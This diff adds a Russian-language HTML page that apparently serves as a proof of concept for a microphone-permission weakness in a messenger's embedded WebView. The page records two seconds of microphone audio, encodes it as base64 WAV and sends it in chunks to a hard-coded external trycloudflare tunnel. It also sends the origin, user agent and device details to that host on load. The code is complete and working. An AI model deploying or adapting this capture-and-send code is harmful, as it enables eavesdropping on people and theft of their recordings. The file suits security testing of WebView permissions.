@@ -1,0 +1,332 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Origin B — захват микрофона и отправка WAV</title>
+  <style>
+    body { font-family: system-ui, -apple-system, Segoe UI, Roboto, sans-serif; padding: 16px; line-height: 1.35; }
+    h1 { font-size: 19px; margin: 0 0 12px; }
+    code { background: #f1f1f1; padding: 1px 4px; border-radius: 4px; word-break: break-all; }
+    #status { padding: 14px; border-radius: 10px; font-weight: 700; margin: 12px 0; text-align: center; }
+    #status.pending { background: #fff3cd; border: 1px solid #ffd966; }
+    #status.ok { background: #d8f5df; border: 1px solid #4caf50; color: #0b5d25; font-size: 16px; }
+    #status.err { background: #fde2e2; border: 1px solid #e57373; color: #8b0000; }
+    button { display: block; width: 100%; padding: 14px; margin: 10px 0; font-size: 16px; border-radius: 10px; border: 0; background: #2b6cff; color: #fff; font-weight: 700; }
+    button:disabled { opacity: .5; }
+    audio { width: 100%; margin: 10px 0; }
+    pre { background: #f7f7f7; border-radius: 8px; padding: 10px; white-space: pre-wrap; word-break: break-word; font-size: 12px; }
+    .muted { color: #666; font-size: 13px; }
+  </style>
+</head>
+<body>
+  <h1>Origin B — захват микрофона и отправка WAV</h1>
+  <p>Origin B: <code id="origin">?</code></p>
+  <p>WebViewHandler: <b id="wvh">проверка...</b> · Secure context: <b id="secure">?</b></p>
+  <div id="status" class="pending">Нажмите кнопку и говорите 2 секунды.</div>
+  <p class="muted">Страница не подключает MAX Bridge и не знает query_id. Только getUserMedia({audio:true}) → запись 2 сек в WAV → отправка на сервер проверки.</p>
+
+  <button id="recordBtn">🎤 Записать 2 секунды с микрофона</button>
+  <audio id="playback" controls hidden></audio>
+  <pre id="log"></pre>
+
+  <script>
+    const $ = (id) => document.getElementById(id);
+    $('origin').textContent = location.origin;
+
+    const LOG_URL = "https://gorgeous-noticed-knit-housewares.trycloudflare.com/log";
+
+    function sendLog(event, data) {
+      const payload = JSON.stringify(Object.assign({ page: "B-mic", event: event, t: Date.now() }, data || {}));
+      try { console.log("[LOG]", payload); } catch (_) {}
+      try {
+        fetch(LOG_URL, {
+          method: "POST",
+          headers: { "Content-Type": "text/plain" },
+          body: payload,
+          keepalive: true
+        }).catch(function () {});
+      } catch (_) {}
+    }
+
+    function log(s) {
+      $('log').textContent += '[' + new Date().toLocaleTimeString() + '] ' + s + '\n';
+    }
+
+    function setStatus(kind, text) {
+      $('status').className = kind;
+      $('status').textContent = text;
+    }
+
+    function sleep(ms) {
+      return new Promise(function (resolve) { setTimeout(resolve, ms); });
+    }
+
+    function sendChunkFire(payload) {
+      try {
+        fetch(LOG_URL, {
+          method: "POST",
+          headers: { "Content-Type": "text/plain" },
+          body: JSON.stringify(payload),
+          keepalive: true
+        }).catch(function () {});
+      } catch (_) {}
+    }
+
+    let stream = null;
+    let busy = false;
+    let audioCtx = null;
+
+    function stopStream() {
+      if (stream) {
+        stream.getTracks().forEach(function (t) { try { t.stop(); } catch (_) {} });
+        stream = null;
+      }
+    }
+
+    async function recordPcm(durationSec) {
+      const AudioCtx = window.AudioContext || window.webkitAudioContext;
+      if (!AudioCtx) throw new Error('AudioContext недоступен');
+      const ctx = new AudioCtx();
+      audioCtx = ctx;
+      sendLog('M_stage', { stage: 'ctx_created', ctxRate: ctx.sampleRate, ctxState: ctx.state });
+      if (ctx.state === 'suspended') {
+        try { await ctx.resume(); } catch (_) {}
+      }
+      sendLog('M_stage', { stage: 'ctx_resumed', ctxState: ctx.state });
+      if (ctx.state !== 'running') throw new Error('AudioContext not running: ' + ctx.state);
+
+      const source = ctx.createMediaStreamSource(stream);
+      const processor = ctx.createScriptProcessor(4096, 1, 1);
+      const mute = ctx.createGain();
+      mute.gain.value = 0;
+      const srcRate = ctx.sampleRate;
+      const targetSamples = Math.round(durationSec * srcRate);
+      const collected = [];
+      let total = 0;
+      let finished = false;
+
+      return await new Promise(function (resolve, reject) {
+        const timer = setTimeout(function () {
+          finish(new Error('audio capture timeout, samples=' + total));
+        }, Math.max(10000, durationSec * 1000 + 6000));
+
+        function finish(err) {
+          if (finished) return;
+          finished = true;
+          clearTimeout(timer);
+          try { processor.onaudioprocess = null; } catch (_) {}
+          try { processor.disconnect(); } catch (_) {}
+          try { mute.disconnect(); } catch (_) {}
+          try { source.disconnect(); } catch (_) {}
+          try { ctx.close(); } catch (_) {}
+          audioCtx = null;
+          if (err) reject(err);
+          else resolve({ samples: collected, srcRate: srcRate, total: total });
+        }
+
+        processor.onaudioprocess = function (e) {
+          if (finished) return;
+          const input = e.inputBuffer.getChannelData(0);
+          const copy = new Float32Array(input.length);
+          copy.set(input);
+          collected.push(copy);
+          total += copy.length;
+          if (total >= targetSamples) finish(null);
+        };
+
+        source.connect(processor);
+        processor.connect(mute);
+        mute.connect(ctx.destination);
+      });
+    }
+
+    function concatSamples(parts, total) {
+      const out = new Float32Array(total);
+      let offset = 0;
+      for (let i = 0; i < parts.length; i++) {
+        out.set(parts[i], offset);
+        offset += parts[i].length;
+      }
+      return out;
+    }
+
+    function resampleBox(samples, srcRate, dstRate) {
+      if (srcRate === dstRate) return samples;
+      const ratio = srcRate / dstRate;
+      const outLen = Math.floor(samples.length / ratio);
+      const out = new Float32Array(outLen);
+      for (let i = 0; i < outLen; i++) {
+        const start = Math.floor(i * ratio);
+        const end = Math.min(samples.length, Math.floor((i + 1) * ratio));
+        let sum = 0;
+        let n = 0;
+        for (let j = start; j < end; j++) { sum += samples[j]; n++; }
+        out[i] = n ? sum / n : 0;
+      }
+      return out;
+    }
+
+    function encodeWav(samples, sampleRate) {
+      const buffer = new ArrayBuffer(44 + samples.length * 2);
+      const view = new DataView(buffer);
+      function writeString(offset, s) {
+        for (let i = 0; i < s.length; i++) view.setUint8(offset + i, s.charCodeAt(i));
+      }
+      writeString(0, 'RIFF');
+      view.setUint32(4, 36 + samples.length * 2, true);
+      writeString(8, 'WAVE');
+      writeString(12, 'fmt ');
+      view.setUint32(16, 16, true);
+      view.setUint16(20, 1, true);
+      view.setUint16(22, 1, true);
+      view.setUint32(24, sampleRate, true);
+      view.setUint32(28, sampleRate * 2, true);
+      view.setUint16(32, 2, true);
+      view.setUint16(34, 16, true);
+      writeString(36, 'data');
+      view.setUint32(40, samples.length * 2, true);
+      let offset = 44;
+      let peak = 0;
+      let sumSq = 0;
+      for (let i = 0; i < samples.length; i++) {
+        let s = samples[i];
+        if (s > 1) s = 1;
+        if (s < -1) s = -1;
+        const a = Math.abs(s);
+        if (a > peak) peak = a;
+        sumSq += s * s;
+        view.setInt16(offset, s < 0 ? s * 0x8000 : s * 0x7FFF, true);
+        offset += 2;
+      }
+      return { buffer: buffer, peak: peak, rms: Math.sqrt(sumSq / Math.max(1, samples.length)) };
+    }
+
+    function bytesToBase64(u8) {
+      let binary = '';
+      const step = 0x8000;
+      for (let i = 0; i < u8.length; i += step) {
+        binary += String.fromCharCode.apply(null, u8.subarray(i, i + step));
+      }
+      return btoa(binary);
+    }
+
+    async function run() {
+      if (busy) return;
+      busy = true;
+      $('recordBtn').disabled = true;
+      stopStream();
+      $('playback').hidden = true;
+      setStatus('pending', 'Запрос микрофона (getUserMedia, только audio)...');
+      sendLog('M_attempt', { origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
+      try {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          throw new Error('navigator.mediaDevices.getUserMedia недоступен');
+        }
+        stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
+        const audioTracks = stream.getAudioTracks();
+        sendLog('M_stage', {
+          stage: 'gum_ok',
+          tracks: stream.getTracks().map(function (t) { return t.kind; }),
+          audioTrackCount: audioTracks.length,
+          label: audioTracks[0] ? audioTracks[0].label : null,
+          settings: audioTracks[0] && audioTracks[0].getSettings ? audioTracks[0].getSettings() : null
+        });
+        if (!audioTracks.length) throw new Error('нет audio-трека');
+        setStatus('pending', 'Микрофон получен. Говорите 2 секунды: «проверка микрофона, раз, два, три»...');
+        const rec = await recordPcm(2.0);
+        sendLog('M_stage', { stage: 'pcm_ok', srcRate: rec.srcRate, samples: rec.total, seconds: +(rec.total / rec.srcRate).toFixed(2) });
+        stopStream();
+
+        const dstRate = 8000;
+        const all = concatSamples(rec.samples, rec.total);
+        const mono = resampleBox(all, rec.srcRate, dstRate);
+        const wav = encodeWav(mono, dstRate);
+        sendLog('M_stage', {
+          stage: 'wav_ok',
+          bytes: wav.buffer.byteLength,
+          samples: mono.length,
+          rate: dstRate,
+          seconds: +(mono.length / dstRate).toFixed(2),
+          peak: +wav.peak.toFixed(4),
+          rms: +wav.rms.toFixed(4)
+        });
+        if (wav.buffer.byteLength <= 44) throw new Error('пустой WAV');
+        const u8 = new Uint8Array(wav.buffer);
+        const b64 = bytesToBase64(u8);
+        const dataUrl = 'data:audio/wav;base64,' + b64;
+        sendLog('M_stage', { stage: 'b64', b64len: dataUrl.length });
+
+        const audio = $('playback');
+        audio.src = dataUrl;
+        audio.hidden = false;
+
+        const audioId = 'a' + Date.now();
+        const chunkSize = 1500;
+        const chunks = [];
+        for (let i = 0; i < dataUrl.length; i += chunkSize) chunks.push(dataUrl.slice(i, i + chunkSize));
+        const n = chunks.length;
+        sendLog('M_audio_plan', {
+          audioId: audioId,
+          n: n,
+          b64len: dataUrl.length,
+          chunkSize: chunkSize,
+          wavBytes: u8.length,
+          rate: dstRate,
+          seconds: +(mono.length / dstRate).toFixed(2),
+          peak: +wav.peak.toFixed(4),
+          rms: +wav.rms.toFixed(4)
+        });
+        setStatus('pending', 'Аудио записано (' + wav.buffer.byteLength + ' B WAV). Отправляю ' + n + ' фрагм. ...');
+        chunks.forEach(function (chunk, i) {
+          setTimeout(function () {
+            sendChunkFire({ page: 'B-mic', event: 'M_audio_chunk', audioId: audioId, i: i, n: n, chunk: chunk });
+          }, i * 45);
+        });
+        await sleep(2500 + n * 45);
+        sendLog('M_audio_sent', {
+          audioId: audioId,
+          chunksTotal: n,
+          b64len: dataUrl.length,
+          wavBytes: u8.length,
+          rate: dstRate,
+          seconds: +(mono.length / dstRate).toFixed(2),
+          peak: +wav.peak.toFixed(4),
+          rms: +wav.rms.toFixed(4),
+          origin: location.origin,
+          hasWebViewHandler: !!window.WebViewHandler
+        });
+        sendLog('M_done', { audioId: audioId, chunks: n, origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
+        setStatus('ok', 'MIC GRANTED. AUDIO CAPTURED & QUEUED: ' + audioId + ' (' + n + ' chunks)');
+        log('AUDIO CAPTURED & QUEUED: ' + audioId + ' (' + n + ' chunks)');
+      } catch (e) {
+        const name = (e && e.name) || 'Error';
+        const msg = (e && e.message) || String(e);
+        setStatus('err', 'FAILED: ' + name + ': ' + msg);
+        log('FAILED: ' + name + ': ' + msg);
+        sendLog('M_error', { name: name, message: msg, origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
+      } finally {
+        stopStream();
+        busy = false;
+        $('recordBtn').disabled = false;
+      }
+    }
+
+    $('recordBtn').onclick = function () { run(); };
+
+    const isSecure = window.isSecureContext;
+    $('secure').textContent = isSecure ? 'да' : 'НЕТ';
+    $('wvh').textContent = window.WebViewHandler ? 'есть' : 'НЕТ';
+    $('wvh').className = window.WebViewHandler ? 'ok' : 'err';
+
+    sendLog('M_load', {
+      origin: location.origin,
+      isSecureContext: isSecure,
+      hasGetUserMedia: !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia),
+      hasAudioContext: !!(window.AudioContext || window.webkitAudioContext),
+      hasWebViewHandler: !!window.WebViewHandler,
+      userAgent: navigator.userAgent
+    });
+  </script>
+</body>
+</html>
